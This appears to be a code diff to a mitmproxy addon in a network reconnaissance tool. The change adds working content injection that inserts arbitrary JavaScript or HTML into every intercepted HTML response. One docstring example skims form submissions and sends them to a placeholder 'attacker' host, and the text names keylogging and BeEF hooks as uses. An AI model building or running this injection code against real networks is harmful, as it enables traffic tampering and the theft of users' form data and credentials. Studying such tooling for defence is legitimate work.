@@ -14,7 +14,7 @@ from typing import Optional
 from netrecon.utils.console import console
 
 
-class HTTPInterceptor:
+class HTTPInterceptor:  # noqa: E302 — content-injection methods added below
     """mitmproxy addon that logs every HTTP/HTTPS flow to JSON.
 
     This class is usable both as a standalone mitmproxy addon and as a
@@ -44,11 +44,63 @@ class HTTPInterceptor:
         self._flows:  list[dict] = []
         self._creds:  list[dict] = []
 
+        # Content injection (optional) — set via inject_js() / inject_html()
+        self._inject_js:   Optional[str] = None
+        self._inject_html: Optional[str] = None
+
         if self._flow_file.exists():
             try:
                 self._flows = json.loads(self._flow_file.read_text())
             except Exception:
                 pass
+
+    # ── Content injection API ─────────────────────────────────────────────────
+
+    def inject_js(self, js_code: str) -> None:
+        """Set a JavaScript payload to inject into every HTML response.
+
+        The JS is wrapped in a ``<script>`` tag and appended before ``</body>``.
+        Useful for demonstrating XSS, keylogging, or BeEF hook injection.
+
+        Args:
+            js_code: Raw JavaScript (without ``<script>`` tags).
+
+        Example::
+
+            interceptor.inject_js("alert('NetRecon: MITM active!')")
+            interceptor.inject_js(
+                "document.forms[0].onsubmit = function(e) {"
+                "  fetch('http://attacker/log?d=' + btoa(new FormData(document.forms[0])));"
+                "}"
+            )
+        """
+        self._inject_js = js_code
+        self._inject_html = None  # exclusive
+
+    def inject_html(self, html_fragment: str) -> None:
+        """Set an HTML fragment to inject into every HTML response.
+
+        Appended immediately before ``</body>``. Useful for injecting
+        banners, fake forms, or iframes.
+
+        Args:
+            html_fragment: Raw HTML string.
+
+        Example::
+
+            interceptor.inject_html(
+                '<div style="position:fixed;top:0;left:0;z-index:9999;'
+                'background:red;color:#fff;padding:10px">'
+                'NetRecon MITM Active</div>'
+            )
+        """
+        self._inject_html = html_fragment
+        self._inject_js = None  # exclusive
+
+    def clear_injection(self) -> None:
+        """Remove any active content injection payload."""
+        self._inject_js = None
+        self._inject_html = None
 
     # ── mitmproxy addon hooks ─────────────────────────────────────────────────
 
@@ -68,7 +120,7 @@ class HTTPInterceptor:
             pass
 
     def response(self, flow) -> None:
-        """Called by mitmproxy for every HTTP response — updates the flow record."""
+        """Called by mitmproxy for every HTTP response — updates the flow record and injects."""
         try:
             resp = flow.response
             url  = flow.request.pretty_url
@@ -78,7 +130,33 @@ class HTTPInterceptor:
                     entry["response_code"] = resp.status_code
                     entry["response_body"] = (resp.get_text(strict=False) or "")[:500]
                     break
+            # Content injection
+            self._maybe_inject(flow)
             self._persist()
+        except Exception:
+            pass
+
+    def _maybe_inject(self, flow) -> None:
+        """Inject JS or HTML into HTML responses if injection is set."""
+        if not (self._inject_js or self._inject_html):
+            return
+        try:
+            resp = flow.response
+            ct = resp.headers.get("content-type", "")
+            if "text/html" not in ct:
+                return
+            body = resp.get_text(strict=False) or ""
+            if self._inject_js:
+                tag = f"<script>{self._inject_js}</script>"
+            else:
+                tag = self._inject_html or ""
+            # Insert before </body> or append
+            if "</body>" in body.lower():
+                idx = body.lower().rfind("</body>")
+                body = body[:idx] + tag + body[idx:]
+            else:
+                body += tag
+            resp.text = body
         except Exception:
             pass
 
